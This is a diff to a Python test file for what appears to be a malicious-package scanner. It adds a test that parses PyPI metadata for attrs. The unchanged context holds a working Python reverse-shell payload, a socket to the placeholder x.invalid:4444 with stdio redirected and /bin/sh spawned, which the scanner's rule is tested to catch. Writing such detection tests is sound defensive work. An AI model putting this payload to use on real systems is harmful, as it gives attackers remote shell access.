@@ -29,3 +29,15 @@ def test_real_reverse_shell_still_caught():
     shell = ("import socket, os, pty\ns = socket.socket()\ns.connect(('x.invalid', 4444))\n"
              "os.dup2(s.fileno(), 0)\nos.dup2(s.fileno(), 1)\nos.dup2(s.fileno(), 2)\npty.spawn('/bin/sh')\n")
     assert "IMPACT-REVSHELL" in rules_of(shell)
+
+
+def test_build_meta_picks_source_repo():
+    from vigil.registry.pypi import build_meta
+    rel = {"info": {"name": "attrs", "version": "26.1.0", "summary": "x", "home_page": None,
+                    "project_urls": {"Funding": "https://github.com/sponsors/hynek",
+                                     "Source Code": "https://github.com/python-attrs/attrs", "Homepage": "https://www.attrs.org"}},
+           "urls": []}
+    proj = {"info": rel["info"], "releases": {"26.1.0": []}}
+    m = build_meta(proj, rel, "26.1.0")
+    assert m.repository == "https://github.com/python-attrs/attrs"
+    assert m.homepage == "https://www.attrs.org"
